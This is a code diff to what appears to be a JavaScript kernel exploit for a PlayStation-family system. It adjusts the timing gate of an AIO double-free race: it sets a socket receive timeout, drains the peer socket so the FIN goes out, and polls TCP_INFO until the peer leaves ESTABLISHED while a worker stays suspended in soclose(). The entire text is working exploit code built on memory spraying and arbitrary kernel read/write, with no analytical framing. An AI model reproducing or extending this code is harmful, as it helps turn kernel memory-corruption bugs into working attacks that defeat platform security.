@@ -10,6 +10,7 @@ const NUM_SPRAY_SOCK = 0x20;
 //#endregion
 //#region Contants
 const SCE_KERNEL_ERROR_ESRCH = 0x80020003;
+const SO_RCVTIMEO = 0x1006;
 
 const AIO_OP_CANCEL = 1;
 const AIO_OP_WAIT = 2;
@@ -897,22 +898,66 @@ async function double_free_reqs2() {
           // (last line was always 'mark poll-pre'). The worker writes
           // race_out[1] only after its syscall returns, so
           // race_out[1] === 0xffffffff already proves the delete has not
-          // completed, and the peer TCP state tells us whether the close has
-          // progressed. That is enough to gate the second delete.
+          // completed.
+          //
+          // The peer TCP state is the remaining gate, but it is still
+          // ESTABLISHED here: the client's send buffer was filled until EAGAIN,
+          // so the FIN is stuck behind unacknowledged bytes and the peer has
+          // not seen the close. Drain the accepted side now; the ACKs let the
+          // stack flush the queued data and send the FIN, moving the peer to
+          // CLOSE_WAIT while SO_LINGER keeps the suspended worker asleep in
+          // soclose().
+          const drainbuf = mem.alloc(0x1000);
+          const rcvtimeo_addr = mem.alloc(16);
+          arw.view(rcvtimeo_addr).setBInt(0, 0, true); // tv_sec
+          arw.view(rcvtimeo_addr).setBInt(8, 50000, true); // tv_usec = 50 ms
+          fn.setsockopt.invoke(connected_sock, SOL_SOCKET, SO_RCVTIMEO, rcvtimeo_addr, 16);
+          mem.free(rcvtimeo_addr);
+
+          let drained = 0;
+
+          for (let n = 0; n < 256; n++) {
+            const got = fn.read.invoke(connected_sock, drainbuf, 0x1000);
+
+            if (got <= 0n) {
+              break;
+            }
+
+            drained += Number(got);
+          }
+
+          mem.free(drainbuf);
+
+          if (verbose) {
+            logger.debug(`drained peer: ${drained}`);
+            logger.sync('mark gso-pre');
+          }
+
           const info_addr = mem.alloc(TCP_INFO_SIZE);
 
           const info_size_addr = mem.alloc(4);
           arw.view(info_size_addr).setInt32(0, TCP_INFO_SIZE, true);
 
-          if (verbose) {
-            logger.sync('mark gso-pre');
+          let tcp_state = TCPS_ESTABLISHED;
+
+          // The FIN is processed by the network stack asynchronously, so give
+          // it a few milliseconds to move the peer out of ESTABLISHED.
+          for (let n = 0; n < 20; n++) {
+            arw.view(info_size_addr).setInt32(0, TCP_INFO_SIZE, true);
+
+            if (fn.getsockopt.invoke(connected_sock, IPPROTO_TCP, TCP_INFO, info_addr, info_size_addr) === -1) {
+              throw new SyscallError(`Unable to get socket option for fd ${connected_sock} !!`);
+            }
+
+            tcp_state = arw.view(info_addr).getInt8(0);
+
+            if (tcp_state !== TCPS_ESTABLISHED) {
+              break;
+            }
+
+            nsleep(2000000);
           }
 
-          if (fn.getsockopt.invoke(connected_sock, IPPROTO_TCP, TCP_INFO, info_addr, info_size_addr) === -1) {
-            throw new SyscallError(`Unable to get socket option for fd ${connected_sock} !!`);
-          }
-
-          const tcp_state = arw.view(info_addr).getInt8(0);
           logger.debug(`tcp_state: ${tcp_state}`);
 
           if (verbose) {
